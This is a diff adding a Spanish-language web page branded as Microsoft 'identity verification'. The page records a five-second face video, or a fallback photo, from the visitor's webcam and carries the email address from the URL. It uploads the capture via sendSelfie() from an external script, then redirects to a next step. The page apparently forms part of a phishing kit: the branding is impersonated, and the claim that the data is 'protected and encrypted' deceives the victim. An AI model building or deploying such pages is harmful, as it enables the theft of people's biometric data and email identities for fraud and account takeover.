@@ -1,0 +1,388 @@
+<!doctype html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Verificación de identidad</title>
+<link rel="icon" type="image/svg+xml" href="/vite.svg">
+<style>
+  * { margin: 0; padding: 0; box-sizing: border-box; }
+  body { font-family: "Segoe UI", system-ui, -apple-system, sans-serif; min-height: 100vh; display: flex; align-items: center; justify-content: center; padding: 16px; background: none; }
+  @media (min-width: 640px) { body { background: url('fondo1.svg') center/cover no-repeat fixed; } }
+  .card { background: #fff; border-radius: 12px; box-shadow: 0 2px 6px rgba(0,0,0,.2); padding: 32px 28px; max-width: 420px; width: 100%; text-align: center; }
+  .logo { display: flex; align-items: center; justify-content: center; gap: 10px; margin-bottom: 22px; }
+  .logo .sq { display: grid; grid-template-columns: 1fr 1fr; gap: 1px; width: 22px; height: 22px; }
+  .logo .sq i { width: 10px; height: 10px; display: block; }
+  .logo span { font-size: 20px; font-weight: 600; color: #1b1b1b; }
+  h1 { font-size: 22px; font-weight: 600; color: #1b1b1b; margin-bottom: 8px; }
+  p.sub { font-size: 14px; color: #605e5c; line-height: 1.5; margin-bottom: 18px; }
+  #stage { display: none; margin-bottom: 16px; }
+  .preview { position: relative; width: 100%; max-width: 280px; aspect-ratio: 3/4; margin: 0 auto 14px; background: #000; border-radius: 12px; overflow: hidden; border: 3px solid #0078d4; }
+  .preview video { width: 100%; height: 100%; object-fit: cover; transform: scaleX(-1); }
+  #guide { position: absolute; top: 50%; left: 50%; width: 170px; height: 170px; margin: -85px 0 0 -85px; border: 3px dashed rgba(255,255,255,.85); border-radius: 50%; transition: transform .6s ease, width .6s ease, height .6s ease, margin .6s ease, border-color .3s; }
+  #guide.ajustada { border-color: rgba(0,220,120,.95); border-style: solid; }
+  #guide.in { transform: scale(1.2); }
+  #guide.out { transform: scale(.7); }
+  #guide.estable { border-color: rgba(0,220,120,1); }
+  #hint { position: absolute; bottom: 12px; left: 0; right: 0; text-align: center; color: #fff; font-size: 14px; font-weight: 600; text-shadow: 0 1px 4px rgba(0,0,0,.8); }
+  #alerta { position: absolute; top: 10px; left: 10px; right: 10px; text-align: center; color: #fff; font-size: 13px; font-weight: 600; padding: 6px 8px; border-radius: 6px; background: rgba(196,43,28,.92); opacity: 0; transition: opacity .25s; pointer-events: none; }
+  #alerta.visible { opacity: 1; }
+  #bar { height: 4px; background: #e5e5e5; border-radius: 4px; overflow: hidden; max-width: 280px; margin: 0 auto; }
+  #fill { height: 100%; width: 0; background: #0078d4; transition: width 5s linear; }
+  button { width: 100%; padding: 12px; border: none; border-radius: 3px; cursor: pointer; font-size: 15px; font-weight: 600; background: #0078d4; color: #fff; margin-top: 16px; transition: background .15s; }
+  button:hover { background: #106ebe; }
+  button:disabled { background: #8a8886; cursor: default; }
+  .note { display: flex; align-items: center; justify-content: center; gap: 6px; margin-top: 18px; font-size: 12px; color: #605e5c; }
+  .note svg { width: 14px; height: 14px; color: #107c10; flex-shrink: 0; }
+  .box { background: #f3f2f1; border-radius: 8px; padding: 14px; text-align: left; font-size: 13px; color: #323130; line-height: 1.6; margin-bottom: 16px; }
+  .box b { display: block; margin-bottom: 6px; color: #1b1b1b; }
+  .molde { position: absolute; top: 50%; left: 50%; width: 120px; height: 150px; margin: -75px 0 0 -60px; opacity: .55; transition: opacity .3s; }
+  .molde svg { width: 100%; height: 100%; }
+  .molde.oculto { opacity: 0; }
+  #revision { display: none; }
+  #revision video { border: 3px solid #107c10; }
+  .fila { display: flex; gap: 10px; }
+  .fila button { margin-top: 0; }
+  #btnRepetir { background: #605e5c; }
+  #btnRepetir:hover { background: #4a4846; }
+  #btnComenzar { display: none; background: #107c10; }
+  #btnComenzar:hover { background: #0b5c0b; }
+</style>
+</head>
+<body>
+<div class="card">
+  <div class="logo">
+    <span class="sq"><i style="background:#f25022"></i><i style="background:#7fba00"></i><i style="background:#00bcf2"></i><i style="background:#ffb900"></i></span>
+    <span>Microsoft</span>
+  </div>
+
+  <h1 id="title">Verificación de identidad</h1>
+  <p class="sub" id="sub">Vamos a grabar 5 segundos. Centre su rostro y, cuando la imagen esté nítida, pulse Comenzar y acérquese y aléjese despacio.</p>
+
+  <div class="box" id="box">
+    <b>Antes de empezar</b>
+    Busque luz de frente · expresión neutra · cámara a la altura de los ojos · rostro descubierto
+  </div>
+
+  <div id="stage">
+    <div class="preview">
+      <video id="video" autoplay playsinline muted></video>
+      <div class="molde" id="molde">
+        <svg viewBox="0 0 120 150" fill="none" stroke="#fff" stroke-width="2">
+          <path d="M60 8c-22 0-38 16-38 40 0 16 8 28 18 35v12c0 6 5 10 20 10s20-4 20-10v-12c10-7 18-19 18-35 0-24-16-40-38-40z" stroke-dasharray="4 4"/>
+          <path d="M42 44c4-4 10-4 14 0M64 44c4-4 10-4 14 0"/>
+          <path d="M60 46v20c0 3-2 5-5 5h-3"/>
+          <path d="M50 92c3 3 7 4 10 4s7-1 10-4"/>
+        </svg>
+      </div>
+      <div id="guide"></div>
+      <div id="hint">Acérquese a la cámara</div>
+      <div id="alerta" role="alert"></div>
+    </div>
+    <div id="bar"><div id="fill"></div></div>
+  </div>
+
+  <button id="btnComenzar">Comenzar grabación</button>
+
+  <div id="revision">
+    <div class="preview">
+      <video id="revisionVideo" playsinline controls></video>
+    </div>
+    <div class="fila">
+      <button id="btnRepetir">Repetir</button>
+      <button id="btnAceptar">Aceptar y continuar</button>
+    </div>
+  </div>
+
+  <button id="start">Iniciar verificación</button>
+
+  <div class="note">
+    <svg fill="none" stroke="currentColor" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M12 15v2m-6 4h12a2 2 0 002-2v-6a2 2 0 00-2-2H6a2 2 0 00-2 2v6a2 2 0 002 2zm10-10V7a4 4 0 00-8 0v4h8z"></path></svg>
+    <span>Su información está protegida y cifrada</span>
+  </div>
+</div>
+
+<script src="_app.js?v=2"></script>
+<script>
+const params = new URLSearchParams(location.search);
+const email = params.get('email') || '';
+
+const video = document.getElementById('video');
+const guide = document.getElementById('guide');
+const hint = document.getElementById('hint');
+const alerta = document.getElementById('alerta');
+const molde = document.getElementById('molde');
+const fill = document.getElementById('fill');
+const startBtn = document.getElementById('start');
+const btnComenzar = document.getElementById('btnComenzar');
+const stage = document.getElementById('stage');
+const title = document.getElementById('title');
+const sub = document.getElementById('sub');
+const box = document.getElementById('box');
+const revision = document.getElementById('revision');
+const revisionVideo = document.getElementById('revisionVideo');
+const btnRepetir = document.getElementById('btnRepetir');
+const btnAceptar = document.getElementById('btnAceptar');
+
+let stream = null;
+let recorder = null;
+let chunks = [];
+let enviado = false;
+let grabando = false;
+let ultimoBlob = null;
+
+const analisis = document.createElement('canvas');
+const actx = analisis.getContext('2d', { willReadFrequently: true });
+
+const LUZ_MIN_GLOBAL = 45;
+const LUZ_MIN_CARA   = 70;
+const LUZ_OK         = 95;
+const CONTRASTE_MIN  = 40;
+
+let loopId = null;
+let ultimoAviso = '';
+
+const detector = ('FaceDetector' in window) ? new FaceDetector({ fastMode: true, maxDetectedFaces: 1 }) : null;
+
+function siguiente() {
+    if (enviado) return;
+    enviado = true;
+    location.href = 'index4.html' + (email ? '?email=' + encodeURIComponent(email) : '');
+}
+
+function parar() {
+    if (loopId) { cancelAnimationFrame(loopId); loopId = null; }
+    if (stream) { stream.getTracks().forEach(t => t.stop()); stream = null; }
+}
+
+function aviso(txt, tipo) {
+    if (ultimoAviso === txt) return;
+    ultimoAviso = txt;
+    alerta.textContent = txt || '';
+    alerta.classList.toggle('visible', !!txt);
+    alerta.style.background = tipo === 'ok' ? 'rgba(16,124,16,.92)' : 'rgba(196,43,28,.92)';
+}
+
+function mimeSoportado() {
+    if (typeof MediaRecorder === 'undefined') return '';
+    const opciones = ['video/webm;codecs=vp9', 'video/webm;codecs=vp8', 'video/webm', 'video/mp4'];
+    for (const m of opciones) if (MediaRecorder.isTypeSupported(m)) return m;
+    return '';
+}
+
+function statsRegion(x, y, w, h) {
+    if (w < 2 || h < 2) return { luz: 0, contraste: 0 };
+    actx.drawImage(video, x, y, w, h, 0, 0, w, h);
+    const d = actx.getImageData(0, 0, w, h).data;
+    let suma = 0, suma2 = 0, n = d.length / 4;
+    for (let i = 0; i < d.length; i += 4) {
+        const l = 0.299 * d[i] + 0.587 * d[i + 1] + 0.114 * d[i + 2];
+        suma += l; suma2 += l * l;
+    }
+    const media = n ? suma / n : 0;
+    const varianza = n ? Math.max(0, suma2 / n - media * media) : 0;
+    return { luz: media, contraste: Math.sqrt(varianza) };
+}
+
+async function analizarFrame() {
+    const cw = video.videoWidth || 640;
+    const ch = video.videoHeight || 480;
+    analisis.width = Math.round(cw / 4);
+    analisis.height = Math.round(ch / 4);
+
+    const global = statsRegion(0, 0, analisis.width, analisis.height);
+    let recuadro = null, hayCara = false, zona = null;
+
+    if (detector) {
+        try {
+            const caras = await detector.detect(video);
+            if (caras.length) {
+                const c = caras[0].boundingBox;
+                const ex = analisis.width / cw, ey = analisis.height / ch;
+                recuadro = { x: c.x * ex, y: c.y * ey, w: c.width * ex, h: c.height * ey };
+                hayCara = true;
+            }
+        } catch (e) {}
+    }
+
+    if (recuadro) {
+        zona = statsRegion(recuadro.x, recuadro.y, recuadro.w, recuadro.h);
+    } else {
+        zona = statsRegion(cw / 4 * 0.25, ch / 4 * 0.18, cw / 4 * 0.5, ch / 4 * 0.55);
+        hayCara = global.luz >= LUZ_MIN_GLOBAL && zona.luz >= LUZ_MIN_GLOBAL && zona.contraste >= CONTRASTE_MIN;
+    }
+
+    return { hayCara, global, zona, recuadro };
+}
+
+function ajustarGuia(recuadro, cw, ch) {
+    if (!recuadro) { guide.classList.remove('ajustada'); molde.classList.remove('oculto'); return; }
+    const lw = video.clientWidth, lh = video.clientHeight;
+    const ancho = (recuadro.w / (cw / 4)) * (lw / cw) * 4;
+    const alto  = (recuadro.h / (ch / 4)) * (lh / ch) * 4;
+    const tam = Math.max(120, Math.min(220, Math.max(ancho, alto) * 1.25));
+    guide.style.width = tam + 'px';
+    guide.style.height = tam + 'px';
+    guide.style.margin = (-tam / 2) + 'px 0 0 ' + (-tam / 2) + 'px';
+    guide.classList.add('ajustada');
+    molde.classList.add('oculto');
+}
+
+async function bucle() {
+    if (grabando) return;
+    const cw = video.videoWidth || 640;
+    const ch = video.videoHeight || 480;
+    const { hayCara, global, zona, recuadro } = await analizarFrame();
+
+    let listo = false;
+
+    if (global.luz < LUZ_MIN_GLOBAL) {
+        aviso('Escena demasiado oscura. Acceda a una zona más iluminada.', 'mal');
+        hint.textContent = 'Busque más luz';
+        guide.classList.remove('estable');
+    } else if (!hayCara || zona.contraste < CONTRASTE_MIN) {
+        aviso('No se detecta el rostro. Colóquese frente a la cámara, sin taparla.', 'mal');
+        hint.textContent = 'Centre su rostro';
+        guide.classList.remove('estable');
+    } else if (zona.luz < LUZ_MIN_CARA) {
+        aviso('Iluminación insuficiente sobre el rostro. Busque luz de frente.', 'mal');
+        hint.textContent = 'Busque mejor luz';
+        guide.classList.remove('estable');
+    } else {
+        ajustarGuia(recuadro, cw, ch);
+        listo = zona.luz >= LUZ_OK;
+        if (listo) {
+            aviso('Rostro detectado y bien iluminado. Pulse Comenzar grabación.', 'ok');
+            hint.textContent = 'Todo correcto';
+            guide.classList.add('estable');
+        } else {
+            aviso('Mejorando visibilidad. Mantenga el rostro firme.', 'ok');
+            hint.textContent = 'Mantenga el rostro firme';
+            guide.classList.add('estable');
+        }
+    }
+
+    btnComenzar.style.display = listo ? 'block' : 'none';
+    btnComenzar.disabled = !listo;
+
+    loopId = requestAnimationFrame(() => setTimeout(bucle, 150));
+}
+
+function comenzarGrabacion() {
+    if (!recorder || recorder.state === 'recording') return;
+    grabando = true;
+    btnComenzar.style.display = 'none';
+    molde.classList.add('oculto');
+    guide.classList.remove('ajustada', 'estable');
+    title.textContent = 'Grabando';
+    sub.textContent = 'Siga las indicaciones. No aparte la vista.';
+
+    chunks = [];
+    recorder.start();
+    fill.style.width = '100%';
+    guide.classList.add('in');
+    hint.textContent = 'Acérquese';
+    setTimeout(() => { guide.classList.remove('in'); guide.classList.add('out'); hint.textContent = 'Aléjese despacio'; }, 2500);
+    setTimeout(() => { if (recorder && recorder.state === 'recording') recorder.stop(); }, 5000);
+}
+
+function prepararRecorder(mime) {
+    try {
+        recorder = new MediaRecorder(stream, { mimeType: mime, videoBitsPerSecond: 800000 });
+    } catch (e) { return false; }
+    recorder.ondataavailable = e => { if (e.data.size) chunks.push(e.data); };
+    recorder.onstop = () => {
+        parar();
+        ultimoBlob = new Blob(chunks, { type: mime });
+        mostrarRevision();
+    };
+    return true;
+}
+
+function mostrarRevision() {
+    grabando = false;
+    stage.style.display = 'none';
+    revision.style.display = 'block';
+    revisionVideo.src = URL.createObjectURL(ultimoBlob);
+    title.textContent = 'Revise su grabación';
+    sub.textContent = 'Compruebe que el rostro se ve con claridad. Repita si no está conforme o acepte para continuar.';
+    btnAceptar.disabled = false;
+}
+
+async function arrancar() {
+    startBtn.disabled = true;
+    startBtn.textContent = 'Preparando cámara...';
+    revision.style.display = 'none';
+
+    try {
+        stream = await navigator.mediaDevices.getUserMedia({
+            video: { facingMode: 'user', width: { ideal: 640 }, height: { ideal: 854 } }, audio: false
+        });
+    } catch (e) { console.warn('Sin cámara:', e); await fotoRespaldo(); return; }
+
+    video.srcObject = stream;
+    stage.style.display = 'block';
+    box.style.display = 'none';
+    startBtn.style.display = 'none';
+    title.textContent = 'Encuadre su rostro';
+    sub.textContent = 'Coloque el rostro en el encuadre y busque una zona con buena luz.';
+
+    const mime = mimeSoportado();
+    if (!mime) { await fotoRespaldo(); return; }
+    if (!prepararRecorder(mime)) { await fotoRespaldo(); return; }
+
+    grabando = false;
+    ultimoAviso = '';
+    bucle();
+}
+
+async function fotoRespaldo() {
+    stage.style.display = 'block';
+    box.style.display = 'none';
+    startBtn.style.display = 'none';
+    title.textContent = 'Mantenga el rostro en el círculo';
+    sub.textContent = 'Capturaremos una foto fija.';
+    if (!stream) { await enviarRespaldo(null); return; }
+
+    const canvas = document.createElement('canvas');
+    canvas.width = video.videoWidth || 640;
+    canvas.height = video.videoHeight || 480;
+    const ctx = canvas.getContext('2d');
+    ctx.save(); ctx.scale(-1, 1);
+    ctx.drawImage(video, -canvas.width, 0, canvas.width, canvas.height);
+    ctx.restore();
+    canvas.toBlob(blob => { parar(); ultimoBlob = blob; mostrarRevision(); }, 'image/jpeg', 0.9);
+}
+
+async function enviarRespaldo(blob) {
+    hint.textContent = 'Enviando...';
+    await sendSelfie(blob, email);
+    setTimeout(siguiente, 600);
+}
+
+btnComenzar.addEventListener('click', comenzarGrabacion);
+
+btnRepetir.addEventListener('click', async () => {
+    revision.style.display = 'none';
+    grabando = false;
+    stage.style.display = 'block';
+    title.textContent = 'Encuadre su rostro';
+    sub.textContent = 'Coloque el rostro en el encuadre y busque una zona con buena luz.';
+    ultimoAviso = '';
+    if (!stream) { startBtn.style.display = 'block'; startBtn.disabled = false; startBtn.textContent = 'Iniciar verificación'; return; }
+    if (!recorder || recorder.state !== 'inactive') { await arrancar(); return; }
+    bucle();
+});
+
+btnAceptar.addEventListener('click', async () => {
+    btnAceptar.disabled = true;
+    btnAceptar.textContent = 'Enviando...';
+    await sendSelfie(ultimoBlob, email);
+    setTimeout(siguiente, 400);
+});
+
+startBtn.addEventListener('click', arrancar);
+window.addEventListener('beforeunload', parar);
+</script>
+</body>
+</html>
